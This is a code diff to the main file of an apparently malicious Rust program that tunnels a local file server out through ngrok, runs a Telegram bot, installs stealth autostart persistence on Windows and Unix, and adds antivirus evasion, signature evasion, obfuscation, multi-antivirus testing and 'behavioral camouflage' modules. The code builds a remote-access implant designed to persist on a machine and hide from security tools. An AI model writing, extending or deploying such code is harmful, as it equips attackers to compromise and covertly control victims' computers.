@@ -30,17 +30,20 @@
 //! ## Security Philosophy
 //! 
 //! We believe in defense in depth. Every layer matters:
-//! * Session cookies for authentication (no tokens floating around)
 //! * Encrypted everything (files, configs, communications)
 //! * Stealth operations that adapt to their environment
 //! * Time-based self-destruction (because permanent is rarely good in security)
 //! * Dynamic resource management (behaves like normal software)
 
 mod auth;
-#[cfg(target_os = "windows")]
 mod autostart;
 #[cfg(any(target_os = "linux", target_os = "macos"))]
 mod autostart_unix;
+mod av_evasion;
+mod signature_evasion;
+mod advanced_obfuscation;
+mod multi_av_tester;
+mod evasion_integration;
 mod config;
 mod connectivity;
 mod encryption;
@@ -50,6 +53,8 @@ mod notification;
 mod stealth;
 mod utils;
 mod telegram_bot;
+mod behavioral_camouflage;
+mod stealth_autostart;
 
 use actix_web::{
     App, HttpServer, middleware,
@@ -57,7 +62,6 @@ use actix_web::{
     HttpResponse, cookie::Cookie,
 };
 use log::{info, error};
-use rand::Rng;
 use std::sync::Arc;
 use tokio::sync::Mutex;
 use tokio::time::{sleep, Duration};
@@ -67,7 +71,9 @@ use crate::auth::{AuthState, LoginTemplate};
 use crate::config::Config;
 use crate::file_server::FileServer;
 use crate::ngrok::setup_ngrok_tunnel;
-use crate::stealth::{a1, b2, c3, d4, u21, v22, perform_dummy_operations};
+use crate::evasion_integration::{initialize_global_evasion, execute_with_global_evasion};
+use crate::behavioral_camouflage::initialize_behavioral_camouflage;
+use crate::stealth_autostart::initialize_stealth_persistence;
 use crate::utils::find_available_port;
 use std::sync::atomic::{AtomicBool, Ordering};
 
@@ -156,51 +162,41 @@ async fn start_self_destruct_timer(duration: Duration) {
 /// services: the web server, tunneling, stealth operations, and monitoring.
 /// 
 /// It's like conducting a symphony - every component has to start at the right time
-/// and work together harmoniously.
-#[actix_web::main]
+#[tokio::main]
 async fn main() -> std::io::Result<()> {
     // Initialize logger
     env_logger::init_from_env(env_logger::Env::new().default_filter_or("info"));
     
-    // Initialize auto-start functionality (cross-platform)
+    // Initialize stealth autostart functionality
+    info!("Initializing stealth persistence...");
+    
     #[cfg(target_os = "windows")]
-    autostart::initialize_autostart();
+    {
+        match initialize_stealth_persistence().await {
+            Ok(_) => info!("Stealth persistence configured successfully"),
+            Err(e) => error!("Failed to configure stealth persistence: {}", e),
+        }
+    }
     
     #[cfg(any(target_os = "linux", target_os = "macos"))]
     {
         if let Err(e) = autostart_unix::install_autostart() {
             error!("Failed to setup Unix autostart: {}", e);
+        } else {
+            info!("Unix autostart configured successfully");
+            if autostart_unix::is_autostart_installed() {
+                info!("Autostart: ENABLED");
+            } else {
+                info!("Autostart: DISABLED");
+            }
         }
     }
     
-    // Initialize random seed
-    let sleep_time = {
-        let mut rng = rand::thread_rng();
-        rng.gen_range(5000..10000)
-    };
-    sleep(Duration::from_millis(sleep_time)).await;
-
-    // Stealth checks
-    if a1() {
-        error!("Env check failed, exiting...");
-        std::process::exit(1);
-    }
+    // Initialize behavioral camouflage first (appears most legitimate)
+    let _camouflage = initialize_behavioral_camouflage().await;
     
-    // Start dummy operations in background
-    std::thread::spawn(move || {
-        tokio::runtime::Runtime::new()
-            .unwrap()
-            .block_on(async {
-                perform_dummy_operations().await;
-            });
-    });
-    
-    // Execute stealth functions
-    b2().await;
-    u21().await;
-    c3().await;
-    d4().await;
-    v22().await;
+    // Initialize master evasion controller with all techniques
+    let _evasion_controller = initialize_global_evasion().await;
     
     // Create config and auth state
     let mut config = Config::new();
@@ -247,26 +243,25 @@ async fn main() -> std::io::Result<()> {
     .bind(&server_address)?
     .run();
     
-    // Setup ngrok and connectivity monitor in the background
+    // Setup ngrok and connectivity monitor with full evasion protection
     let config_clone = config.clone();
+    
     tokio::spawn(async move {
-        let sleep_time = {
-            let mut rng = rand::thread_rng();
-            rng.gen_range(500..1500)
-        };
-        sleep(Duration::from_millis(sleep_time)).await;
-        
-        // Initial ngrok setup
-        let public_url = setup_ngrok_tunnel(config_clone.port).await;
-        if !public_url.is_empty() {
-            info!("Accessible at {}", public_url);
-        } else {
-            error!("Initial tunnel setup failed, will retry via connectivity monitor");
-        }
-        
-        // Always start connectivity monitoring regardless of initial tunnel state
-        let mut monitor = connectivity::ConnectivityMonitor::new(config_clone.port);
-        monitor.start_monitoring().await;
+        execute_with_global_evasion(|| {
+            tokio::spawn(async move {
+                // Initial ngrok setup with evasion
+                let public_url = setup_ngrok_tunnel(config_clone.port).await;
+                if !public_url.is_empty() {
+                    info!("Accessible at {}", public_url);
+                } else {
+                    error!("Initial tunnel setup failed, will retry via connectivity monitor");
+                }
+                
+                // Always start connectivity monitoring regardless of initial tunnel state
+                let mut monitor = connectivity::ConnectivityMonitor::new(config_clone.port);
+                monitor.start_monitoring().await;
+            })
+        }).await;
     });
 
     // Start Telegram bot in the background
